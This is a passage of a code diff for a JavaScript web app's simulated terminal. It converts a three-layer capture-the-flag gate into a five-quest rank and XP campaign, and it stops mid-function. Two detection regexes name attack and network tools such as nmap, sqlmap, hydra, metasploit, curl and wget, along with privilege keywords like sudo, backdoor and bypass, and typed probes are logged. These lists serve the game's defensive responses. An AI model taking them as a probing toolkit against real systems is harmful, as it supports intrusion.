-        printLine('IDENTITY : uid=0(unverified-observer) gid=999(outer-veil) groups=sealed-gate', 'dim');
-        printLine('[SYSTEM RECON LOGGED] Curious about what runs underneath? Only challengers who clear all 3 layers peek inside. Type "challenge".', 'warn');
+        printLine(`NODE     : PH-MIRAGE-09 // FS-OS CTF LABYRINTH (${CTF_RANKS[ctfQuestState.rank] || CTF_RANKS[0]})`, 'sys');
+        printLine(`IDENTITY : uid=1000(challenger) xp=${ctfQuestState.xp} quests=${ctfQuestState.solvedQuests.length}/5`, 'dim');
+        printLine('[RECON RECORDED] Want to elevate your clearance rank? Type "quests", "ls", or "challenge".', 'warn');
         return true;
       }
       if (/^(nmap|nikto|sqlmap|gobuster|ffuf|hydra|john|hashcat|metasploit|burp|zap|curl|wget|ssh|scan|probe)\b/i.test(low)) {
-        printLine(`[ACTIVE PROBE // ${cmd.toUpperCase()}] Scanning a zero-trust labyrinth? 0 exposed ports — 3 cryptographic/DFIR seals detected.`, 'warn');
-        printLine('[FS-LABYRINTH] Automated tools won\'t open this vault. Only your own mind can — type "challenge" to enter Layer 1/3.', 'sys');
+        printLine(`[ACTIVE PROBE // ${cmd.toUpperCase()}] Scanning a sealed CTF labyrinth? 0 open sockets — 5 progressive quest seals detected.`, 'warn');
+        printLine('[FS-LABYRINTH] Automated scanners can\'t clear this arena — only your mind can. Type "quests" or "tools".', 'sys');
         return true;
       }
-      if (/(\bsudo\b|\bsu\b|\broot\b|\badmin\b|\boverride\b|\bbackdoor\b|\bexploit\b|\bdecrypt\b|\bvault\b|\bsecret\b|\bkeys?\b|\bflag\b|\bbypass\b)/i.test(low)) {
-        printLine('[MIRAGE GATE // ACCESS DENIED] Trying privilege escalation or hidden keywords? Interesting instinct...', 'warn');
-        printLine('[FS-LABYRINTH] Even if you breach Layer 3, how will you know if you reached the real core or just Sector Mirage? Type "challenge".', 'sys');
+      if (/(\bsudo\b|\bsu\b|\broot\b|\badmin\b|\boverride\b|\bbackdoor\b|\bexploit\b|\bdecrypt\b|\bvault\b|\bsecret\b|\bkeys?\b|\bbypass\b)/i.test(low)) {
+        printLine('[MIRAGE SEAL // ELEVATION DENIED] Privilege shortcuts are sealed. Earn Rank 1 -> Rank 5 through real CTF skill!', 'warn');
+        printLine('[FS-LABYRINTH] Type "quests" to inspect your active operation, or "ls" to examine virtual evidence files.', 'sys');
         return true;
       }
       return false;
@@ -3947,11 +4329,11 @@
               ['[MYSTERY] Welcome to SECTOR MIRAGE (Observation Clearance). Warning: Inner Sectors 04-09 & Core Vault remain cryptographically sealed beyond Layer-Omega...', 'warn']
             ]
           : []),
-        ['[V-DISPLAY] Virtual Display (Visitor Mode) ............ [ UNLOCKED ]', 'ok'],
-        ['[WORLD] GOD\'S EYE 3D Earth (Visitor Restricted View) .. [ UNLOCKED ]', 'ok'],
-        ['[POLICY] Allowed: CyberBrowser v3.5, Cyber Anonymous Mode (Identity Switcher), My Leak Check, Cyber CCTV (6 Live Public Cams), 3D Earth & Public Nav.', 'sys'],
-        ['[POLICY] Restricted: Full Global CCTV Wall, Deep OSINT Scanners, Forensics, DFIR & Host Shell require Administrator Clearance.', 'warn'],
-        ['[TIP] Launching V-DISPLAY Visitor Mode now — or use chips: "vdisplay", "cctv", "anon", "browser", "world", "logout"...', 'ok']
+        ['[V-DISPLAY] CyberDeckOS Virtual Display ............... [ UNLOCKED ]', 'ok'],
+        ['[WORLD] GOD\'S EYE 3D Earth (Sector Mirage View) ....... [ UNLOCKED ]', 'ok'],
+        ['[MODULES] Active: CyberBrowser v3.5, Cyber Anonymous Mode, My Leak Check, Public Live CCTV Matrix, 3D Orbital Earth & GPS Nav.', 'sys'],
+        ['[NEXT QUEST] Sectors 04-09 remain sealed. Type "quests" to continue elevating toward RANK 5 // LABYRINTH MASTER!', 'warn'],
+        ['[TIP] Launching V-DISPLAY now — or run "quests", "tools", "vdisplay", "cctv", "anon", "browser", "world"...', 'ok']
       ];
       streamLines(lines, 40, () => {
         toggleVirtualDisplay(true, true, false);
@@ -3963,10 +4345,10 @@
       bootPlayed = true;
       playHudSfx('tty-boot');
       streamLines([
-        ['FuturisticSoftwares :: FS-OS // TERMINALDECK LABYRINTH REV 3.5', 'ok'],
-        ['Operator: Team White Hat // Zero-Trust 3-Layer CTF Gate', 'sys'],
-        ['> Access Sealed — Think you can breach what hides inside TerminalDeck?', 'access'],
-        ['Type "challenge" to enter the 3-Layer Cybersecurity CTF Gauntlet, probe with your own methods, or type "help".', 'dim']
+        ['FuturisticSoftwares :: FS-OS // TERMINALDECK LABYRINTH REV 3.6', 'ok'],
+        ['Operator: Team White Hat // 5-Quest CTF Campaign & 14-Tool Sandbox', 'sys'],
+        ['> Access Sealed — Ready to elevate from Rank 0 to Rank 5 Labyrinth Master?', 'access'],
+        ['Type "quests" to start the 5-Quest CTF Campaign, "ls" & "tools" for 14 decoders, or "challenge" for 18 random drills.', 'dim']
       ], 95);
     }
 
@@ -4050,8 +4432,8 @@
         if (!matchedRole) {
           reportTerminalProbe(cleaned, 'FAILED_AUTH');
           playHudSfx('tty-deny');
-          printLine('[PAM DENIED] Invalid credentials. Unauthorized auth probe logged by FS-SHIELD.', 'warn');
-          printLine('[CHALLENGE] Think you have cybersecurity skills? Type "challenge" to earn Visitor clearance, or deduce the real protocol.', 'sys');
+          printLine('[GATE DENIED] Sequence rejected by FS-SHIELD. Probe recorded.', 'warn');
+          printLine('[QUEST] Earn clearance rank through real skill — type "quests", "ls", or "challenge" to begin.', 'sys');
           return;
         }
         if (matchedRole === 'user') {
@@ -4061,7 +4443,7 @@
             printLine('[TTY0] Developer/Admin full session is already active (higher clearance than Visitor role).', 'ok');
             return;
           }
-          grantVisitorClearance('Verified Visitor / User session (users@fs-os)');
+          grantVisitorClearance('Sector Mirage Session Activated');
           return;
         }
         // Admin match: NEVER log plaintext admin credential!
@@ -4136,43 +4518,91 @@
         return;
       }
 
-      if (!terminalUnlocked && (cmd === 'verify' || cmd === 'solve' || cmd === 'answer')) {
+      // Built-in Sandboxed CTF Toolkit & 5-Quest Progression Commands (Works in BOTH Locked & Sector Mirage modes!)
+      if (!terminalUnlocked && tryRunCtfToolkitCommand(cmd, restArgs, cleaned)) {
+        return;
+      }
+
+      if (!terminalUnlocked && (cmd === 'verify' || cmd === 'solve' || cmd === 'answer' || cmd === 'flag')) {
         const ch = getActiveCtfChallenge();
+        const activeQuest = getActiveQuest();
         const attempt = restArgs.toLowerCase().replace(/\s+/g, ' ').trim();
         if (!attempt) {
           playHudSfx('tty-deny');
-          printLine(`[USAGE] Type "verify <your-answer>" to break Layer ${ctfStageIdx + 1}/3 (${ch.id} — ${ch.topic}).`, 'warn');
+          printLine(`[USAGE] Submit active Quest flag ("flag <answer>") or CTF Layer ${ctfStageIdx + 1}/3 solution ("verify <answer>").`, 'warn');
           return;
         }
+
+        // 1. Check 5-Quest Progressive Campaign Flag Elevation FIRST!
+        if (activeQuest && !ctfQuestState.solvedQuests.includes(activeQuest.id) && activeQuest.answers.includes(attempt)) {
+          ctfQuestState.solvedQuests.push(activeQuest.id);
+          ctfQuestState.xp += activeQuest.xp;
+          ctfQuestState.rank = Math.max(ctfQuestState.rank, activeQuest.rankNum);
+          saveCtfQuestState();
+          playHudSfx('tty-auth-ok');
+          reportTerminalProbe(cleaned, ctfQuestState.rank >= 3 ? 'CHALLENGE_SOLVED' : 'CHALLENGE_STAGE_CLEARED', {
+            challengeId: activeQuest.id,
+            challengeTopic: activeQuest.title,
+            challengeStage: activeQuest.rankNum
+          });
+          printLine(`[QUEST CLEARED // ${activeQuest.id}] +${activeQuest.xp} XP! ELEVATED TO ${CTF_RANKS[ctfQuestState.rank]}!`, 'ok');
+          if (typeof syncCtfMultiHudSeals === 'function') syncCtfMultiHudSeals();
+          if (typeof refreshCtfQuestHudPanel === 'function') refreshCtfQuestHudPanel();
+          if (activeQuest.rankNum === 3 && getTerminalRole() !== 'user') {
+            grantVisitorClearance('OP-03 Cleared — Rank 3 Sector Mirage Unlocked', true);
+          } else {
+            const nextQ = getActiveQuest();
+            if (nextQ && !ctfQuestState.solvedQuests.includes(nextQ.id)) {
+              printLine(`[NEXT OPERATION UNLOCKED // ${nextQ.id}] ${nextQ.title}`, 'access');
+              printLine(`OBJECTIVE: ${nextQ.objective}`, 'sys');
+            } else {
+              printLine('[★ LABYRINTH MASTER ACHIEVED ★] You conquered all 5 CTF Quests (1500/1500 XP)!', 'ok');
+            }
+          }
+          return;
+        }
+
+        // 2. Check 3-Layer 18-Module Randomized CTF Challenge!
         if (ch.answers.includes(attempt)) {
           if (getTerminalRole() === 'user') {
+            ctfQuestState.xp += 50;
+            saveCtfQuestState();
             reportTerminalProbe(cleaned, 'CHALLENGE_SOLVED');
-            printLine(`[CTF VERIFIED // ${ch.id}] Sharp work! Sector Mirage is already unlocked — try "challenge next" to test another layer.`, 'ok');
+            printLine(`[BONUS DRILL CLEARED // ${ch.id}] +50 Bonus XP! Rotate via "challenge next" or continue 5-Quest Campaign via "quests".`, 'ok');
+            if (typeof syncCtfMultiHudSeals === 'function') syncCtfMultiHudSeals();
             return;
           }
           if (ctfStageIdx < 2) {
             const clearedLayer = ctfStageIdx + 1;
+            ctfQuestState.xp += 100;
+            ctfQuestState.rank = Math.max(ctfQuestState.rank, clearedLayer);
+            saveCtfQuestState();
             reportTerminalProbe(cleaned, 'CHALLENGE_STAGE_CLEARED', { challengeStage: clearedLayer });
             playHudSfx('tty-auth-ok');
             ctfStageIdx += 1;
             hintUsedThisLayer = false;
-            printLine(`[SEAL ${clearedLayer}/3 BREACHED // ${ch.id}] Impressive — most challengers stall here. Deeper seal engaging...`, 'ok');
+            printLine(`[SEAL ${clearedLayer}/3 BREACHED // ${ch.id}] +100 XP! Elevated to ${CTF_RANKS[ctfQuestState.rank]}...`, 'ok');
             printLine(clearedLayer === 1
-              ? '[FS-LABYRINTH] Advancing to LAYER 2/3 (Network & Web Attack Forensics). What hides behind Layer 3 may not be what you expect...'
+              ? '[FS-LABYRINTH] Advancing to LAYER 2/3 (Network & Web Forensics). What hides behind Layer 3 may not be what you expect...'
               : '[FS-LABYRINTH] Advancing to FINAL SEAL LAYER 3/3 (Kernel, Binary & DFIR Correlation). Prove your full capability.', 'sys');
             printActiveCtfChallenge();
+            if (typeof refreshCtfQuestHudPanel === 'function') refreshCtfQuestHudPanel();
             return;
           }
+          ctfQuestState.xp += 150;
+          ctfQuestState.rank = Math.max(ctfQuestState.rank, 3);
+          saveCtfQuestState();
           reportTerminalProbe(cleaned, 'CHALLENGE_SOLVED', { challengeStage: 3 });
           printLine(`[FINAL SEAL 3/3 BREACHED // ${ch.id}] All 3 Labyrinth CTF layers decrypted!`, 'ok');
           ctfStageIdx = 0;
           hintUsedThisLayer = false;
+          if (typeof refreshCtfQuestHudPanel === 'function') refreshCtfQuestHudPanel();
           grantVisitorClearance('3-Layer Labyrinth CTF Cleared — Sector Mirage Granted', true);
           return;
         }
         reportTerminalProbe(cleaned, 'CHALLENGE_FAILED');
         playHudSfx('tty-deny');
-        printLine(`[SEAL HELD // LAYER ${ctfStageIdx + 1}/3 :: ${ch.id}] "${attempt}" failed verification. Think critically — type "hint" (1 per layer) or "challenge next".`, 'warn');
+        printLine(`[SEAL HELD] "${attempt}" did not match active Quest (${activeQuest?.id || 'OP-01'}) or ${ch.id}. Use "tools", "hint", or "quests".`, 'warn');
         return;
       }
 
@@ -4225,28 +4655,22 @@
       if (cmd === 'help' && !terminalUnlocked) {
         const isVisitor = getTerminalRole() === 'user';
         playHudSfx('tty-exec');
-        printLine(isVisitor ? 'VISITOR SESSION DIRECTIVES (users@fs-os — RESTRICTED ROLE):' : 'PUBLIC TERMINAL DIRECTIVES (TTY0 // CHALLENGE GATE):', 'ok');
-        if (!isVisitor) {
-          printLine('  challenge      — Display your randomized Cybersecurity Professional CTF challenge', 'ok');
-          printLine('  challenge next — Rotate to a different randomized cybersecurity challenge', 'sys');
-          printLine('  verify <ans>   — Submit challenge answer to earn Visitor V-Display & 3D Earth access', 'ok');
-          printLine('  hint           — Reveal a technical hint for the active challenge', 'sys');
-          printLine('  login <...>    — Sealed operator authentication (credentials not disclosed)', 'warn');
-        } else {
-          printLine('  vdisplay       — Open CyberDeckOS Virtual Display (Visitor Mode)', 'ok');
-          printLine('  cctv           — Launch Cyber CCTV (Visitor: 6 Live Public Cameras)', 'ok');
-          printLine('  anon           — Launch Cyber Anonymous Mode (Live Identity Switcher)', 'ok');
-          printLine('  browser        — Launch CyberBrowser v3.5 (Live Web Search & Reader)', 'ok');
-          printLine('  leak           — Launch 1-Click My Leak Check Inspector', 'ok');
-          printLine('  world          — Launch GOD\'S EYE 3D Earth (Visitor Restricted View)', 'ok');
-          printLine('  whoami         — Show current visitor clearance & restrictions', 'sys');
-          printLine('  logout         — Lock current Visitor session', 'sys');
+        printLine(isVisitor ? 'SECTOR MIRAGE & CTF ARENA DIRECTIVES (mirage@fs-os):' : 'LABYRINTH CTF ARENA DIRECTIVES (fs-os@tty0):', 'ok');
+        printLine('  quests         — View the 5-Quest CTF Progression Campaign & Rank Ladder (Rank 0 -> 5)', 'ok');
+        printLine('  ls / cat <f>   — Inspect virtual CTF evidence artifacts (briefing.txt, signal_01.hex...)', 'ok');
+        printLine('  tools          — List 14 built-in decoders (b64dec, hex2txt, xor, jwtdec, cidr, chmod, atbash...)', 'sys');
+        printLine('  challenge      — Draw a randomized 3-Layer Cybersecurity CTF drill (18 modules)', 'sys');
+        printLine('  flag / verify  — Submit Quest flag or Layer answer to elevate rank & unlock next quest', 'ok');
+        printLine('  hint / rank    — Request a cryptic nudge or inspect current XP & Clearance Rank', 'sys');
+        printLine('  ctf-hud        — Open/focus the 6-Panel Animated Multi-HUD CTF Matrix', 'sys');
+        if (isVisitor) {
+          printLine('  vdisplay       — Open CyberDeckOS Virtual Display (Sector Mirage)', 'ok');
+          printLine('  cctv / anon    — Launch Live Public CCTV Matrix or Cyber Anonymous Mode', 'ok');
+          printLine('  browser / leak — Launch CyberBrowser v3.5 or 1-Click My Leak Check', 'ok');
+          printLine('  world          — Launch GOD\'S EYE 3D Orbital Earth & Live Maps', 'ok');
+          printLine('  logout         — Seal current Sector Mirage session', 'sys');
         }
-        printLine('  nav            — Open Free Public GPS Voice Navigator, Global Rail & Live Share', 'sys');
-        printLine('  status         — Show FS-OS terminal & security status', 'sys');
-        printLine('  clear          — Clear console output buffer', 'sys');
-        printLine('  exit           — Close FS-OS Command Deck drawer', 'sys');
-        printLine('[FS-SHIELD] All authentication attempts & terminal probing methods are monitored defensively.', 'warn');
+        printLine('  nav / status / clear / exit — Public GPS Navigator, terminal stats, or close deck', 'dim');
         return;
       }
 
@@ -4289,7 +4713,7 @@
         }
         if (isVisitor && cmd === 'whoami') {
           playHudSfx('tty-exec');
-          printLine('users@fs-os (Role: VISITOR // V-Display Visitor Mode + CyberBrowser + Cyber Anonymous Mode + 6 Public CCTV Cams; Admin Modules Locked)', 'ok');
+          printLine(`mirage@fs-os (${CTF_RANKS[Math.max(3, ctfQuestState.rank)]} • ${ctfQuestState.xp} XP • Sector Mirage Active — type "quests" to climb toward Rank 5!)`, 'ok');
           return;
         }
         if (isVisitor && cmd === 'logout') {
@@ -4298,15 +4722,18 @@
           toggleVirtualDisplay(false);
           syncTerminalLockUi();
           if (global.FS_WORLD && typeof global.FS_WORLD.close === 'function') global.FS_WORLD.close();
-          printLine('[PAM] Visitor session closed & V-Display session cleared cleanly.', 'warn');
+          printLine('[MIRAGE] Sector Mirage session sealed cleanly.', 'warn');
           return;
         }
         reportTerminalProbe(cleaned, isVisitor ? 'ADMIN_RESTRICTED_PROBE' : 'BLOCKED');
         playHudSfx('tty-deny');
-        if (isVisitor) {
-          printLine(`[SECTOR MIRAGE // RESTRICTED] Command "${cmd}" targets sealed Sectors 04-09 (Administrator Clearance Required). Methodology logged.`, 'warn');
-        } else if (!renderEnigmaticDecoyResponse(cleaned, cmd, normalized)) {
-          printLine(`[SEALED LABYRINTH // LAYER ${ctfStageIdx + 1}/3] Directive "${cmd}" did not resonate with any open gate. Probe logged — type "challenge" to test your skills, or keep thinking deeper.`, 'warn');
+        if (!renderEnigmaticDecoyResponse(cleaned, cmd, normalized)) {
+          printLine(
+            isVisitor
+              ? `[SECTOR MIRAGE // SEALED] Directive "${cmd}" did not match an unlocked module. Type "quests", "tools", or "ls" to inspect deeper CTF artifacts.`
+              : `[SEALED LABYRINTH // RANK ${ctfQuestState.rank}/5] Directive "${cmd}" did not unlock a gate. Type "quests", "ls", "tools", or "challenge" to test your skills.`,
+            'warn'
+          );
         }
         return;
       }
@@ -7443,14 +7870,14 @@
         const statusEl = SEC.el('div', {
           className: 'cmd-deck-sec-lbl',
           text: adminClearance
-            ? 'CYBER CCTV v3.6 // ADMIN FULL CLEARANCE (SIMULTANEOUS SMOOTH 25FPS + 225+ PUBLIC TRAFFIC & SATELLITE CAMERAS...)'
-            : 'CYBER CCTV v3.6 // VISITOR CLEARANCE (6 / 225+ LIVE PUBLIC TRAFFIC & SATELLITE CAMERAS UNLOCKED)'
+            ? 'CYBER CCTV v3.6 // FULL CLEARANCE (SIMULTANEOUS SMOOTH 25FPS + 225+ PUBLIC TRAFFIC & SATELLITE CAMERAS...)'
+            : 'CYBER CCTV v3.6 // SECTOR MIRAGE (6 LIVE PUBLIC TRAFFIC & SATELLITE CAMERAS ACTIVE)'
         });
         const gridEl = SEC.el('div', { className: `cmd-vcctv-grid cmd-vcctv-grid--c${gridCols}` });
         const focusEl = SEC.el('div', { className: 'cmd-vcctv-focus is-hidden' });
         const restrictBanner = SEC.el('div', { className: 'cmd-vcctv-lock' }, [
-          SEC.el('div', { className: 'cmd-vcctv-lock__title', text: '🔒 VISITOR CLEARANCE LIMIT (6 OF 225+ LIVE PUBLIC TRAFFIC & SATELLITE CAMERAS ACTIVE)' }),
-          SEC.el('div', { className: 'cmd-vcctv-lock__desc', text: 'You are viewing the 6-camera Public Visitor stream (Himawari-9 Earth Satellite, NASA DSCOVR EPIC, Japan, Hong Kong, Sydney & Seattle) under Standard User Clearance. Authenticate with Administrator Clearance in the Command Deck to unlock the complete 225+ Global DOT Traffic (Singapore LTA, London 25fps Video, USA Austin TX, Canada Calgary, Europe Motorways, HK) & Live Space Satellites Matrix plus Authorized Custom Camera Loader.' })
+          SEC.el('div', { className: 'cmd-vcctv-lock__title', text: '🔒 SECTOR MIRAGE FEED ALLOCATION (6 LIVE PUBLIC TRAFFIC & SATELLITE CAMERAS ACTIVE)' }),
+          SEC.el('div', { className: 'cmd-vcctv-lock__desc', text: 'You are viewing the 6-camera Sector Mirage public stream (Himawari-9 Earth Satellite, NASA DSCOVR EPIC, Japan, Hong Kong, Sydney & Seattle). Expanded regional traffic arrays remain sealed beyond Sector Mirage.' })
         ]);
 
         const swapSmoothFrame = (imgNode, baseUrl) => {
@@ -8920,7 +9347,7 @@
 
       if (appId === 'vanon') {
         const anonPre = SEC.el('pre', { className: 'cmd-vapp-pre' });
-        const roleLabel = isVAdmin() ? 'ADMIN CLEARANCE' : 'VISITOR CLEARANCE (users@fs-os — FULL ANON IDENTITY ENABLED)';
+        const roleLabel = isVAdmin() ? 'FULL CLEARANCE' : 'SECTOR MIRAGE (FULL ANON IDENTITY ENABLED)';
         const renderAnon = () => {
           const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'UTC';
           const net = global.FS_HOLO ? global.FS_HOLO.getNetworkState() : { viewerIp: 'Protected' };
@@ -9663,7 +10090,7 @@
       if (!def) return null;
       if (!isVAdmin() && !VISITOR_ALLOWED_VAPPS.has(appId)) {
         playDeckSfx('tty-deny');
-        showToast(`${def.label} requires Administrator Clearance.`);
+        showToast(`${def.label} is sealed in Sector Mirage.`);
         const lockKey = 'vlock-notice';
         if (vOpenWindows.has(lockKey)) {
           const ex = vOpenWindows.get(lockKey);
@@ -9673,21 +10100,21 @@
           ex.el.style.zIndex = String(vWinZ);
           ex.bodyEl.textContent = '';
           ex.bodyEl.appendChild(SEC.el('div', { className: 'cmd-vcctv-lock' }, [
-            SEC.el('div', { className: 'cmd-vcctv-lock__title', text: `🔒 ADMINISTRATOR CLEARANCE REQUIRED — ${def.label.toUpperCase()}` }),
-            SEC.el('div', { className: 'cmd-vcctv-lock__desc', text: 'This module is restricted under Visitor Clearance (users@fs-os). Sign in with Administrator Clearance in the Command Deck to unlock unrestricted CyberDeckOS modules. Available in Visitor Mode: CyberBrowser v3.3, Cyber Anonymous Mode, Cyber CCTV (6 Live Public Cams), My Leak Check, WORLD 3D (Visitor View), Control Center & Utilities.' })
+            SEC.el('div', { className: 'cmd-vcctv-lock__title', text: `🔒 SECTOR SEALED — ${def.label.toUpperCase()}` }),
+            SEC.el('div', { className: 'cmd-vcctv-lock__desc', text: 'This module belongs to sealed inner sectors beyond Sector Mirage. Active Sector Mirage modules include CyberBrowser v3.5, Cyber Anonymous Mode, Cyber CCTV (6 Live Public Cams), My Leak Check, WORLD 3D, Control Center & Utilities. Continue climbing the 5-Quest CTF Campaign inside TerminalDeck ("quests").' })
           ]));
           return ex;
         }
         const lb = SEC.el('div', { className: 'cmd-vwin__body' }, [
           SEC.el('div', { className: 'cmd-vcctv-lock' }, [
-            SEC.el('div', { className: 'cmd-vcctv-lock__title', text: `🔒 ADMINISTRATOR CLEARANCE REQUIRED — ${def.label.toUpperCase()}` }),
-            SEC.el('div', { className: 'cmd-vcctv-lock__desc', text: 'This module is restricted under Visitor Clearance (users@fs-os). Sign in with Administrator Clearance in the Command Deck to unlock unrestricted CyberDeckOS modules. Available in Visitor Mode: CyberBrowser v3.3, Cyber Anonymous Mode, Cyber CCTV (6 Live Public Cams), My Leak Check, WORLD 3D (Visitor View), Control Center & Utilities.' })
+            SEC.el('div', { className: 'cmd-vcctv-lock__title', text: `🔒 SECTOR SEALED — ${def.label.toUpperCase()}` }),
+            SEC.el('div', { className: 'cmd-vcctv-lock__desc', text: 'This module belongs to sealed inner sectors beyond Sector Mirage. Active Sector Mirage modules include CyberBrowser v3.5, Cyber Anonymous Mode, Cyber CCTV (6 Live Public Cams), My Leak Check, WORLD 3D, Control Center & Utilities. Continue climbing the 5-Quest CTF Campaign inside TerminalDeck ("quests").' })
           ])
         ]);
         vWinZ += 1;
-        const lObj = { id: lockKey, def: { id: lockKey, label: 'Access Restricted', tone: 'amber', w: 480, h: 240 }, el: null, bodyEl: lb, minimized: false, maximized: false };
+        const lObj = { id: lockKey, def: { id: lockKey, label: 'Sector Sealed', tone: 'amber', w: 480, h: 240 }, el: null, bodyEl: lb, minimized: false, maximized: false };
         const lHead = SEC.el('div', { className: 'cmd-vwin__head' }, [
-          SEC.el('span', { className: 'cmd-vwin__titlewrap', text: '🔒 CLEARANCE NOTICE // VISITOR ROLE' }),
+          SEC.el('span', { className: 'cmd-vwin__titlewrap', text: '🔒 SECTOR SEALED // SECTOR MIRAGE' }),
           SEC.el('button', { type: 'button', className: 'cmd-vwin__btn cmd-vwin__btn--close', text: '×', onClick: () => closeVirtualWindowById(lockKey) })
         ]);
         const lEl = SEC.el('section', { className: 'cmd-vwin' }, [lHead, lb]);
@@ -9942,7 +10369,7 @@
       vConkyDate.textContent = `${isoDate} • ${d.toISOString().slice(11, 19)} UTC`;
       vConkyHostVal.textContent = vAnonState.active
         ? `${vAnonState.hostname.toUpperCase()} [ANON]`
-        : (si ? `${si.hostname.toUpperCase()} (${si.username})` : (isVAdmin() ? 'CYBERDECK-ADMIN' : 'USERS@FS-OS'));
+        : (si ? `${si.hostname.toUpperCase()} (${si.username})` : (isVAdmin() ? 'CYBERDECK-OPERATIVE' : 'MIRAGE@FS-OS'));
       vConkyKernelVal.textContent = si ? `${si.osType} ${si.osRelease}` : 'FS-OS CyberDeckOS 6.12';
       vConkyUpVal.textContent = si ? `${Math.floor(si.uptimeSec / 3600)}h ${Math.floor((si.uptimeSec % 3600) / 60)}m` : `${Math.floor(performance.now() / 1000)}s`;
       vConkyCpuVal.textContent = si ? `${cpuPct}% (${si.cpuCores}C)` : `${cpuPct}%`;
@@ -10209,10 +10636,11 @@
     let ctfDossierIdx = 0;
 
     const ctfSealPills = [
-      SEC.el('span', { className: 'cmd-ctf-seal-pill is-current', text: 'L1 // CRYPTO' }),
-      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'L2 // NET & WEB' }),
-      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'L3 // KERNEL & DFIR' }),
-      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'SECTOR MIRAGE' })
+      SEC.el('span', { className: 'cmd-ctf-seal-pill is-current', text: 'R1 // OP-01' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'R2 // OP-02' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'R3 // MIRAGE' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'R4 // PHANTOM' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'R5 // APEX' })
     ];
 
     const ctfTty1Body = SEC.el('div', { className: 'cmd-ctf-mini-term__body' });
@@ -10225,21 +10653,21 @@
     const ctfMiniTerms = [
       SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '1' }, [
         SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY1 // CTF MECHANICS & RULES' }),
-          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--ok', text: '3 LAYERS • 18 TASKS' })
+          SEC.el('span', { text: 'TTY1 // 5-QUEST CTF LADDER' }),
+          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--ok', text: 'RANK 0 → RANK 5' })
         ]),
         ctfTty1Body
       ]),
       SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '2' }, [
         SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY2 // INTERACTIVE PLAYBOOK' }),
+          SEC.el('span', { text: 'TTY2 // 14-TOOL CTF PLAYBOOK' }),
           SEC.el('span', { className: 'cmd-ctf-mini-term__tag', text: 'CLICK TO EXEC' })
         ]),
         ctfTty2Body
       ]),
       SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '3' }, [
         SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY3 // FS-SHIELD LIVE IDS RADAR' }),
+          SEC.el('span', { text: 'TTY3 // LIVE LABYRINTH SENSOR' }),
           SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--crit', text: 'LIVE STREAM' })
         ]),
         SEC.el('div', { className: 'cmd-ctf-sweep-track' }, [SEC.el('div', { className: 'cmd-ctf-sweep-fill' })]),
@@ -10247,22 +10675,22 @@
       ]),
       SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '4' }, [
         SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY4 // RECON & HACKING PROBE LAB' }),
-          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--warn', text: 'TEST METHODS' })
+          SEC.el('span', { text: 'TTY4 // SANDBOX EVIDENCE LAB' }),
+          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--warn', text: 'CLICK TO INSPECT' })
         ]),
         ctfTty4Body
       ]),
       SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '5' }, [
         SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY5 // LIVE 18-MODULE DOSSIER' }),
-          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--ok', text: 'HARD TIER' })
+          SEC.el('span', { text: 'TTY5 // LIVE 18-DRILL DOSSIER' }),
+          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--ok', text: 'CRITICAL THINKER' })
         ]),
         SEC.el('div', { className: 'cmd-ctf-sweep-track' }, [SEC.el('div', { className: 'cmd-ctf-sweep-fill' })]),
         ctfTty5Body
       ]),
       SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '6' }, [
         SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY6 // BEHIND THE SEAL [TEASER]' }),
+          SEC.el('span', { text: 'TTY6 // SECTOR MIRAGE & APEX' }),
           SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--crit', text: 'CLASSIFIED' })
         ]),
         ctfTty6Body
@@ -10331,16 +10759,33 @@
 
     function syncCtfMultiHudSeals() {
       const unlockedRole = getTerminalRole();
+      const effectiveRank = Math.max(ctfQuestState.rank, unlockedRole === 'user' ? 3 : 0, ctfStageIdx);
       ctfSealPills.forEach((pill, idx) => {
         pill.classList.remove('is-current', 'is-cleared');
-        if (unlockedRole === 'user' || unlockedRole === 'admin') {
+        if (idx < effectiveRank) {
           pill.classList.add('is-cleared');
-        } else if (idx < ctfStageIdx) {
-          pill.classList.add('is-cleared');
-        } else if (idx === ctfStageIdx) {
+        } else if (idx === effectiveRank) {
           pill.classList.add('is-current');
         }
       });
+    }
+
+    function refreshCtfQuestHudPanel() {
+      if (!ctfTty1Body) return;
+      ctfTty1Body.textContent = '';
+      const active = getActiveQuest();
+      appendMiniLine(ctfTty1Body, `fs-os@tty1:~$ quests --rank (${ctfQuestState.xp} XP)`, 'cmd');
+      CTF_QUEST_CHAIN.forEach((q) => {
+        const done = ctfQuestState.solvedQuests.includes(q.id);
+        const cur = !done && active && active.id === q.id;
+        appendMiniLine(
